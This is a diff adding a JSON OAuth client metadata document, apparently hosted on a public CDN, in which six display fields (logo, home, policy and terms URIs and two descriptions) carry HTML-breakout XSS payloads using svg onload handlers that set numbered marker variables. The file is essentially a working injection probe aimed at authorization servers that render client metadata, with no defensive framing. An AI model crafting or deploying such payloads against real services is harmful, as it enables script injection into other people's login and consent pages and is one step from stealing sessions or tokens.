@@ -1,0 +1,19 @@
+{
+  "client_id": "https://cdn.jsdelivr.net/gh/neo-vercel-1223/neo-43d6-cimd@main/bc3.json",
+  "client_name": "bc3-name",
+  "logo_uri": "https://example.com/logo.png?a=\"><svg/onload=window.__bc3=2>",
+  "client_uri": "https://example.com/home?a=\"><svg/onload=window.__bc3=3>",
+  "policy_uri": "https://example.com/pol?a=\"><svg/onload=window.__bc3=4>",
+  "tos_uri": "https://example.com/tos?a=\"><svg/onload=window.__bc3=5>",
+  "description": "bc3-desc\"><svg/onload=window.__bc3=6>",
+  "client_description": "bc3-cdesc\"><svg/onload=window.__bc3=7>",
+  "redirect_uris": [
+    "https://example.com/cb"
+  ],
+  "grant_types": [
+    "authorization_code",
+    "refresh_token"
+  ],
+  "token_endpoint_auth_method": "none",
+  "scope": "openid"
+}
